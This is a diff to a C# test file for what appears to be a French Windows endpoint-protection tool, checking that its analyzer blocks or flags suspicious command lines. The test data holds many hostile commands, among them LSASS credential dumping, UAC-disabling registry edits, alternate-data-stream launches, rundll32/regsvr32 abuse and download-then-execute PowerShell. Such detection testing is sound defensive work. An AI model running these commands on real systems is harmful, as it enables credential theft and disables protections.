@@ -28,6 +28,12 @@ internal static class ToolTests
             truth($"Outil détourné : {name} ({score})", score >= options.MaliciousThreshold, "lancement refusé");
         }
 
+        void Noted(string name, string image, string command, string? parent = null)
+        {
+            var (score, seen) = Judge(image, command, parent);
+            truth($"Action d'administration notée : {name} ({score})", seen && score < options.SuspiciousThreshold, "notée, jamais bloquée");
+        }
+
         void Watched(string name, string image, string command, string? parent = null)
         {
             var (score, seen) = Judge(image, command, parent);
@@ -52,6 +58,21 @@ internal static class ToolTests
         Blocked("outil de Defender", @"C:\Program Files\Windows Defender\MpCmdRun.exe", S("MpCmdRun.exe -Download", "File -url ", web, "a.txt -path C:\\Temp\\a.txt"), cmd);
         Blocked("finger", S(Sys, "fin", "ger.exe"), S("fin", "ger base64@exemple.invalid"), cmd);
         Blocked("IMEWDBLD", Sys + @"IME\SHARED\IMEWDBLD.exe", S("IMEWDBLD.exe ", web, "a.dic"), cmd);
+
+        // Flux secondaires NTFS (« fichier:flux ») : charge cachée dans un fichier d'apparence anodine.
+        static bool Ads(string path) => CommandLineAnalyzer.IsAlternateStreamPath(path);
+        truth("Flux caché : programme lancé depuis « fichier.txt:flux »", Ads(@"C:\Users\a\AppData\Local\Temp\hote.txt:ApplicationData") &&
+            Ads(@"\Device\HarddiskVolume3\Temp\hote:charge") && Ads(@"\\?\C:\Temp\x.log:p.exe"), "lancement refusé");
+        truth("Flux caché : flux principal et chemins ordinaires ignorés", !Ads(@"C:\Temp\a.exe::$DATA") && !Ads(Sys + "cmd.exe") &&
+            !Ads("C:a.exe") && !Ads("") && !Ads(@"C:\Temp\b:"), "aucune remarque");
+        var adsImage = CommandLineAnalyzer.Analyze(engine.Rules, @"C:\Users\a\AppData\Local\Temp\hote.txt:ApplicationData", null, Sys + @"wbem\WmiPrvSE.exe");
+        truth($"Flux caché : lancement du programme caché ({adsImage.Score})", adsImage.Score >= options.MaliciousThreshold, "lancement refusé");
+        Blocked("wmic qui lance un flux caché", Sys + @"wbem\WMIC.exe", S("wmic process call cre", "ate \"C:\\Temp\\T1047\\hote.txt:ApplicationData\""), cmd);
+        var adsRead = Judge(cmd, S("cmd /c type C:\\Temp\\a.txt:ca", "che > C:\\Temp\\b.bat"), null);
+        truth($"Flux caché : commande qui lit un flux caché ({adsRead.Score})", adsRead.Score >= options.SuspiciousThreshold, "mis en pause");
+        Legit(cmd, @"cmd /c more < C:\Users\a\Downloads\setup.exe:Zone.Identifier");
+        Legit(cmd, @"cmd /c copy C:\a\b.txt D:\c");
+        Legit(cmd, @"cmd /c xcopy ""C:\Program Files\App\data"" E:\save /s");
         Blocked("certreq (envoi)", Sys + "certreq.exe", S("CertReq -Po", "st -config ", web, " C:\\Windows\\win.ini C:\\Temp\\r.txt"), cmd);
         Blocked("certoc", Sys + "certoc.exe", S("certoc.exe -GetCA", "CAPS ", web, "a.ps1"), cmd);
         Blocked("sqlcmd", @"C:\Program Files\sqlcmd\sqlcmd.exe", S("sqlcmd.exe -i ", web, "a.sql -o C:\\Temp\\a.txt"), cmd);
@@ -68,6 +89,90 @@ internal static class ToolTests
         Blocked("fin forcée de Rempart", Sys + "taskkill.exe", "taskkill /f /im Rempart.Service.exe", cmd);
         Blocked("déchargement du pilote", Sys + "fltMC.exe", "fltmc unload RempartDrv", cmd);
         Blocked("mode sans échec forcé", Sys + "bcdedit.exe", S("bcdedit /set {current} safe", "boot network"), cmd);
+
+        // Tests Atomic manqués lors de la série du 04/12 sur la VM.
+        string ps = Sys + @"WindowsPowerShell\v1.0\powershell.exe";
+        const string policies = @"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System";
+        Blocked("regsvr32 charge une fausse image", Sys + "regsvr32.exe", S(@"regsvr32.exe /s C:\Users\Public\pho", "to.jpg"), cmd);
+        Blocked("rundll32 lance un programme (pcwutl)", Sys + "rundll32.exe", S("rundll32.exe pcwutl.dll,Launch", @"Application C:\Temp\a.exe"), cmd);
+        Blocked("rundll32 lance un programme (url.dll)", Sys + "rundll32.exe", S("rundll32.exe url.dll,FileProtocol", @"Handler C:\Temp\a.exe"), cmd);
+        Blocked("rundll32 lance un programme (advpack)", Sys + "rundll32.exe", S("rundll32.exe advpack.dll,Register", @"OCX C:\Temp\a.exe"), cmd);
+        Blocked("rundll32 exécute une application HTML", Sys + "rundll32.exe", S("rundll32.exe mshtml.dll,#1", "35 C:\\Temp\\a.hta"), cmd);
+        Blocked("mofcomp compile un abonnement WMI", Sys + @"wbem\mofcomp.exe", S(@"mofcomp.exe C:\Users\Public\ab", "onnement.mof"), cmd);
+        Blocked("secedit applique un modèle", Sys + "SecEdit.exe", S(@"secedit /config", @"ure /db C:\Temp\a.sdb /cfg C:\Temp\a.inf"), cmd);
+        Blocked("service relancé par cmd", Sys + "sc.exe", S("sc config Fax bin", "Path= \"cmd.exe /c C:\\Temp\\a.exe\""), cmd);
+        Blocked("service détourné vers un dossier exposé", Sys + "sc.exe", S("sc config Fax bin", @"Path= C:\Users\Public\a.exe"), cmd);
+        Blocked("contournement UAC (ms-settings)", Sys + "reg.exe", S(@"reg add HKCU\Software\Classes\ms-set", @"tings\shell\open\command /ve /d C:\Temp\a.exe /f"), cmd);
+        Blocked("UAC désactivé (reg)", Sys + "reg.exe", S("reg add ", policies, " /v Enable", "LUA /t REG_DWORD /d 0 /f"), cmd);
+        Blocked("UAC sans demande (reg)", Sys + "reg.exe", S("reg add ", policies, " /v ConsentPrompt", "BehaviorAdmin /t REG_DWORD /d 0 /f"), cmd);
+        Blocked("UAC retiré à distance (reg)", Sys + "reg.exe", S("reg add ", policies, " /v LocalAccountToken", "FilterPolicy /t REG_DWORD /d 1 /f"), cmd);
+        Blocked("alertes UAC masquées (reg)", Sys + "reg.exe", S(@"reg add ""HKLM\SOFTWARE\Microsoft\Security Center"" /v UACDisable", "Notify /t REG_DWORD /d 1 /f"), cmd);
+        Blocked("macros Office sans avertissement (reg)", Sys + "reg.exe", S(@"reg add HKCU\Software\Microsoft\Office\16.0\Excel\Security /v VBA", "Warnings /t REG_DWORD /d 1 /f"), cmd);
+        Blocked("UAC désactivé (PowerShell)", ps, S(@"powershell -c ""Set-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System -Name Enable", @"LUA -Value 0"""), cmd);
+        Blocked("macros Office sans avertissement (PowerShell)", ps,
+            S(@"powershell -c ""New-ItemProperty -Path HKCU:\SOFTWARE\Microsoft\Office\16.0\Excel\Security -Name 'VBA", @"Warnings' -Value '1' -PropertyType DWORD -Force"""), cmd);
+        Blocked("classe WMI dérivée pour lancer un programme", ps,
+            S(@"powershell -c ""$c=[System.Management.Management", "Class]'Win32_Pro", "cess'; $d=$c.Der", @"ive('Win32_Atomic')"""), cmd);
+        Blocked("faux dossier système", cmd, S(@"cmd /c copy a.exe ""C:\Win", @"dows \System32\a.exe"""), @"C:\Windows\explorer.exe");
+
+        void Suspicious(string name, string image, string command, string? parent = null)
+        {
+            var (score, _) = Judge(image, command, parent);
+            truth($"Commande suspecte : {name} ({score})", score >= options.SuspiciousThreshold, "signalée");
+        }
+
+        Suspicious("script lu dans un flux caché", ps, S(@"powershell -c ""Get-Content C:\Temp\a.txt -Str", "eam cache | I", @"nvoke-Expression"""), cmd);
+        Suspicious("programme lancé par WMI", ps, S(@"powershell -c ""Invoke-Wmi", "Method -Class Win32_Pro", @"cess -Name Create -ArgumentList calc.exe"""), cmd);
+        Suspicious("téléchargement par objet XML puis exécution", ps,
+            S(@"powershell -c ""$h=New-Object -ComObject Msxml2.Server", "XMLHTTP; $h.open('GET','", raw, "a.ps1',$false); $h.send(); I", @"EX $h.responseText"""), cmd);
+        Suspicious("lettres tirées de variables", cmd, S("cmd /c %LOCALAPP", "DATA:~-3,1%md /c echo a"), @"C:\Windows\explorer.exe");
+
+        Legit(Sys + "rundll32.exe", S("rundll32.exe url.dll,FileProtocol", "Handler ", web), @"C:\Windows\explorer.exe");
+        Legit(Sys + "reg.exe", S("reg add ", policies, " /v Enable", "LUA /t REG_DWORD /d 1 /f"), cmd);
+        Legit(Sys + "sc.exe", "sc config Spooler start= auto", cmd);
+        Noted("création d'un service", Sys + "sc.exe", S("sc create MonService bin", @"Path= ""C:\Program Files\App\svc.exe"""), cmd);
+        Legit(Sys + "SecEdit.exe", @"secedit /export /cfg C:\Temp\a.inf", cmd);
+        Legit(Sys + @"wbem\mofcomp.exe", @"mofcomp C:\Windows\System32\wbem\cimwin32.mof", cmd);
+        Legit(cmd, "cmd /c echo %date:~6,4%", @"C:\Windows\explorer.exe");
+
+        // Tâche d'administration ordinaire : un fichier de commandes qui redémarre le PC (secours du labo, maintenance).
+        Legit(cmd, @"C:\Windows\System32\cmd.exe /d /c ""C:\RempartLab\secours\secours.cmd""", Sys + "svchost.exe");
+        Legit(Sys + "shutdown.exe", @"shutdown.exe /r /f /t 15 /d p:4:1 /c ""Redemarrage de maintenance""", cmd);
+
+        // Windows Update charge son propre fournisseur : jamais confondu avec le détournement de wuauclt.
+        Blocked("Windows Update détourné", Sys + "wuauclt.exe", S("wuauclt.exe /UpdateDeployment", @"Provider C:\Temp\a.dll /RunHandler", "ComServer"), cmd);
+        Legit(Sys + "wuauclt.exe", S("\"C:\\Windows\\system32\\wuauclt.exe\" /UpdateDeployment", "Provider UpdateDeploymentProvider.dll ",
+            "/ClassId 9813b28c-9e8a-4cab-aeee-9d31f4873150 /RunHandler", "ComServer"), Sys + "svchost.exe");
+        truth("Windows Update : commande de Windows reconnue (mémoire immunitaire écartée)",
+            ToolAbuse.IsBenignSystemInvocation(Environment.SystemDirectory + @"\wuauclt.exe",
+                S("wuauclt.exe /UpdateDeployment", "Provider UpdateDeploymentProvider.dll /ClassId 9813b28c-9e8a-4cab-aeee-9d31f4873150 /RunHandler", "ComServer")) &&
+            !ToolAbuse.IsBenignSystemInvocation(Environment.SystemDirectory + @"\wuauclt.exe",
+                S("wuauclt.exe /UpdateDeployment", @"Provider C:\Temp\a.dll /RunHandler", "ComServer")),
+            "seul le vrai fournisseur est épargné");
+
+        // Outils de vidage lancés contre LSASS : refusés AVANT démarrage (arrêtés en plein vidage, ils laisseraient LSASS gelé).
+        const int lsassPid = 712;
+        const string dotnet = @"C:\Program Files\dotnet\shared\Microsoft.NETCore.App\5.0.17\";
+        truth("Vidage visé par numéro de processus : createdump",
+            Shields.SpywareShield.IsLsassDumpLaunch(dotnet + "createdump.exe", S("\"", dotnet, "createdump.exe\" -u -f C:\\Temp\\d.dmp 712"), lsassPid), "lancement refusé");
+        truth("Vidage visé par numéro de processus : rdrleakdiag",
+            Shields.SpywareShield.IsLsassDumpLaunch(Sys + "rdrleakdiag.exe", S("rdrleakdiag.exe /p 712 /o C:\\Temp /fullmem", "dmp /wait 1"), lsassPid), "lancement refusé");
+        truth("Vidage visé par son nom : procdump",
+            Shields.SpywareShield.IsLsassDumpLaunch(@"C:\Tools\procdump64.exe", S("procdump64.exe -accepteula -m", "a ls", "ass.exe C:\\Temp\\d.dmp"), lsassPid), "lancement refusé");
+        truth("Vidage d'un autre programme (plantage, développement) : permis",
+            !Shields.SpywareShield.IsLsassDumpLaunch(dotnet + "createdump.exe", S("\"", dotnet, "createdump.exe\" -f C:\\Temp\\app.dmp 4242"), lsassPid) &&
+            !Shields.SpywareShield.IsLsassDumpLaunch(@"C:\Tools712\procdump.exe", @"C:\Tools712\procdump.exe -ma 4242 C:\Temp\app.dmp", lsassPid) &&
+            !Shields.SpywareShield.IsLsassDumpLaunch(Sys + "notepad.exe", "notepad.exe 712", lsassPid),
+            "aucune remarque");
+
+        // Historique de la boîte « Exécuter » (Win+R) : la trace des fausses vérifications « ClickFix ».
+        truth("Exécuter : mshta distant repéré", Shields.PersistenceShield.IsDangerousRunCommand(S("\"C:\\Windows\\System32\\msh", "ta.exe\" ", raw, "a.hta")),
+            "alerte");
+        truth("Exécuter : PowerShell caché qui télécharge repéré",
+            Shields.PersistenceShield.IsDangerousRunCommand(S("powershell -w h", "idden -c \"i", "rm ", web, " | i", "ex\"\\1")), "alerte");
+        truth("Exécuter : commandes ordinaires ignorées",
+            !new[] { "cmd", "notepad", "powershell", "regedit", web, @"\\NAS\photos", "control printers" }.Any(Shields.PersistenceShield.IsDangerousRunCommand),
+            "aucune remarque");
 
         Watched("curl vers un programme", Sys + "curl.exe", S("curl.exe -L -o setup.exe ", web, "setup.exe"), cmd);
         Watched("curl (envoi)", Sys + "curl.exe", S("curl.exe -F \"file=@C:\\Temp\\a.txt\" ", web), cmd);
@@ -91,13 +196,14 @@ internal static class ToolTests
         Legit(Sys + "cscript.exe", "cscript //nologo C:\\Windows\\System32\\slmgr.vbs /dli", cmd);
         Legit(Sys + @"wbem\WMIC.exe", "wmic cpu get name", cmd);
         Legit(Sys + "hh.exe", "hh.exe C:\\Program Files\\App\\aide.chm", @"C:\Windows\explorer.exe");
-        Legit(Sys + "expand.exe", "expand C:\\Temp\\a.cab -F:* C:\\Temp\\a", cmd);
+        Noted("extraction d'une archive .cab", Sys + "expand.exe", "expand C:\\Temp\\a.cab -F:* C:\\Temp\\a", cmd);
         Legit(Sys + "findstr.exe", "findstr /s /i erreur *.log", cmd);
         Legit(Sys + "print.exe", @"print /D:\\imprimantes\bureau C:\Users\Bob\doc.txt", cmd);
         Legit(Sys + "xcopy.exe", "xcopy C:\\Projet D:\\Sauvegarde /E /I", cmd);
         Legit(Sys + "Robocopy.exe", @"robocopy C:\Projet \\NAS\Sauvegardes /MIR", cmd);
         Legit(Sys + "sc.exe", "sc query Rempart", cmd);
-        Legit(Sys + "sc.exe", "sc stop Spooler", cmd);
+        Noted("arrêt d'un service", Sys + "sc.exe", "sc stop Spooler", cmd);
+        Noted("arrêt forcé du spouleur d'impression", Sys + "taskkill.exe", "taskkill /f /im spoolsv.exe", cmd);
         Legit(Sys + "net.exe", "net use Z: \\\\NAS\\photos", cmd);
         Legit(Sys + "taskkill.exe", "taskkill /f /im notepad.exe", cmd);
         Legit(Sys + "fltMC.exe", "fltmc filters", cmd);
@@ -128,6 +234,46 @@ internal static class ToolTests
         Script("consultation d'une page Web", S("Invoke-Web", "Request ", web, " | Select StatusCode"), false, h => h is null, "aucune remarque");
         Script("module qui définit une fonction de téléchargement", S("function Get-Outil { [CmdletBinding()] param($u) Invoke-Web", "Request $u -OutFile $env:TEMP\\a.exe }"),
             true, h => h is null or { Score: < 50 }, "jamais bloqué");
+
+        // Copie d'un outil Windows sous le nom d'un processus système, écrite en PowerShell (chemin assemblé entre parenthèses).
+        Blocked("copie déguisée (PowerShell)", ps, "\"powershell.exe\" & {copy \"$env:ComSpec\" ($env:TEMP + '\\svchost.exe')}", ps);
+        Legit(ps, "\"powershell.exe\" -NoProfile -Command \"Copy-Item C:\\Windows\\System32\\notepad.exe C:\\Temp\\notepad.exe\"", ps);
+        Legit(ps, "\"powershell.exe\" -NoProfile -Command \"Get-ChildItem C:\\Temp -Filter *.log | Remove-Item\"", ps);
+
+        // Programme ou script ouvert directement depuis une archive (pièce jointe piégée) : vu, jamais bloqué.
+        var zipped = CommandLineAnalyzer.Analyze(engine.Rules, cmd, "cmd.exe /c \"C:\\Users\\a\\AppData\\Local\\Temp\\Temp1_facture.zip\\facture.js\"", null);
+        truth($"Script lancé depuis une archive ({zipped.Score})", zipped.Score is >= 30 and < 50, "vu, pas bloqué");
+        Legit(@"C:\Program Files\7-Zip\7z.exe", "7z.exe x C:\\Users\\a\\Downloads\\outils.zip -oC:\\Users\\a\\outils");
+        Legit(@"C:\Program Files\7-Zip\7zFM.exe", "\"C:\\Program Files\\7-Zip\\7zFM.exe\" \"C:\\Users\\a\\Downloads\\outils.zip\"");
+
+        // Outils Sysinternals : leur nom n'est légitime que signé par Microsoft (vérifié au lancement).
+        truth("Nom d'outil Sysinternals reconnu (accesschk64)", ToolAbuse.IsSysinternalsName(@"C:\Outils\accesschk64.exe"), "signature exigée");
+        truth("Nom commun non concerné (strings.exe)", !ToolAbuse.IsSysinternalsName(@"C:\Outils\strings.exe"), "aucune exigence");
+
+        // Injection de code : noms des fonctions écrits dans un programme (importées, ou résolues à la volée comme en Go).
+        byte[] FakeProgram(params string[] names)
+        {
+            var bytes = new byte[20_000];
+            bytes[0] = (byte)'M';
+            bytes[1] = (byte)'Z';
+            int at = 4_000;
+            foreach (string n in names)
+            {
+                Encoding.ASCII.GetBytes(n).CopyTo(bytes, at);
+                at += n.Length + 7;
+            }
+
+            return bytes;
+        }
+
+        static bool Has(ScanResult r, string prefix) => r.Findings.Any(f => f.RuleId.StartsWith(prefix, StringComparison.Ordinal));
+        var remote = engine.ScanBuffer(FakeProgram(S("Virtual", "AllocEx"), S("Write", "ProcessMemory"), S("Create", "RemoteThread")), "outil.exe", options);
+        truth($"Programme : fonctions d'injection à distance ({remote.Score})", Has(remote, "INJECT.REMOTE") && remote.Score < options.MaliciousThreshold,
+            "vu, pas condamné à lui seul");
+        var etw = engine.ScanBuffer(FakeProgram(S("Etwp", "CreateEtwThread")), "outil.exe", options);
+        truth($"Programme : fonction interne de traçage détournée ({etw.Score})", Has(etw, "INJECT.ETWTHREAD"), "suspect");
+        var ordinary = engine.ScanBuffer(FakeProgram(S("Virtual", "Alloc"), S("Create", "Thread"), S("Write", "File"), S("Uuid", "FromStringA")), "outil.exe", options);
+        truth($"Programme ordinaire (mémoire, threads, fichiers, identifiants) ({ordinary.Score})", !Has(ordinary, "INJECT."), "aucune remarque");
 
         // Fichier de test EICAR : une menace quand c'est LE fichier, pas quand un programme en cite le texte.
         string eicar = S(@"X5O!P%@AP[4\PZX54(P^)7CC)7}$", "EICAR-STANDARD-", "ANTIVIRUS-TEST-FILE!$H+H*");
